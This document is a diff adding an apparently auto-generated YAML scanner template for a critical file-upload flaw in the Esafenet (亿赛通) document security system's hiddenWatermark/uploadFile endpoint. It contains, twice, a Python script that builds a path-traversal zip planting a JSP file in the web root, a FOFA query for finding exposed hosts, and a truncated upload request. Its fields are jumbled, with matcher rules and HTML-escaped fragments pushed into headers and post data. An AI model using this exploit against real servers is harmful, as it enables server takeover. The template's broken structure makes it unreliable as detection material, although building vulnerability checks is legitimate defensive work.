@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-5257'
+Name: '亿赛通电子文档安全管理系统hiddenWatermark文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/CDGServer3/js/ceshi.jsp'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/119.0
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - status_code==200 && contains_all(body,"Hello World!")
+      %3C/pre%3E
+      ## 亿赛通电子文档安全管理系统hiddenWatermark文件上传漏洞
+      亿某通电子文档安全管理系统 hiddenWatermark/uploadFile接口处存在文件上传漏洞，恶意攻击者可能上传恶意文件进而获取服务器的控制权限
+      ## fofa
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】亿赛通电子文档安全管理系统hiddenWatermark文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E亿赛通电子文档安全管理系统hiddenWatermark文件上传漏洞%3C/h2%3E
+  %3Cp%3E亿某通电子文档安全管理系统 hiddenWatermark/uploadFile接口处存在文件上传漏洞，恶意攻击者可能上传恶意文件进而获取服务器的控制权限%3C/p%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eapp="亿赛通电子文档安全管理系统"
+  %3C/pre%3E
+  %3Ch2%3E使用py文件构造压缩包脚本%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eimport zipfile
+  def tests(evil_file_name, zip_data):
+   with zipfile.ZipFile(evil_file_name, 'w') as zip_file:
+   for key, value in zip_data.items():
+   print("Key:", key)
+   # 重命名文件
+   zip_info = zipfile.ZipInfo(key)
+   zip_info.compress_type = zipfile.ZIP_DEFLATED
+   zip_file.writestr(zip_info, value)
+  # 定义 zipData 字典
+  zip_data = {
+   "../../../js/ceshi.jsp": "<%\n out.println(\"Hello World!\");new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>",
+   "theme/theme/theme1.xml": "<!--{\"FileName\":\"aaa\",\"FileSize\":\"222\",\"UserName\":\"aa\",\"Department\":\"aa\",\"UserID\":\"aa\",\"time\":\"123\"}-->"
+  }
+  try:
+   tests("ceshi.zip", zip_data)
+  except Exception as e:
+   print(e)
+  %3C/pre%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /CDGServer3/hiddenWatermark/uploadFile HTTP/1.1
+  Host: 127.0.0.1
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-8308）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108308
+  https://github.com/wy876/POC/assets/139549762/6f1b065b-3681-450c-808d-1697f494100e
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 亿赛通电子文档安全管理系统hiddenWatermark文件上传漏洞
+    Description: |
+      【语料描述】亿赛通电子文档安全管理系统hiddenWatermark文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E亿赛通电子文档安全管理系统hiddenWatermark文件上传漏洞%3C/h2%3E
+      %3Cp%3E亿某通电子文档安全管理系统 hiddenWatermark/uploadFile接口处存在文件上传漏洞，恶意攻击者可能上传恶意文件进而获取服务器的控制权限%3C/p%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eapp="亿赛通电子文档安全管理系统"
+      %3C/pre%3E
+      %3Ch2%3E使用py文件构造压缩包脚本%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport zipfile
+      def tests(evil_file_name, zip_data):
+       with zipfile.ZipFile(evil_file_name, 'w') as zip_file:
+       for key, value in zip_data.items():
+       print("Key:", key)
+       # 重命名文件
+       zip_info = zipfile.ZipInfo(key)
+       zip_info.compress_type = zipfile.ZIP_DEFLATED
+       zip_file.writestr(zip_info, value)
+      # 定义 zipData 字典
+      zip_data = {
+       "../../../js/ceshi.jsp": "<%\n out.println(\"Hello World!\");new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>",
+       "theme/theme/theme1.xml": "<!--{\"FileName\":\"aaa\",\"FileSize\":\"222\",\"UserName\":\"aa\",\"Department\":\"aa\",\"UserID\":\"aa\",\"time\":\"123\"}-->"
+      }
+      try:
+       tests("ceshi.zip", zip_data)
+      except Exception as e:
+       print(e)
+      %3C/pre%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /CDGServer3/hiddenWatermark/uploadFile HTTP/1.1
+      Host: 127.0.0.1
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-8308）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-8308)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-8308). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
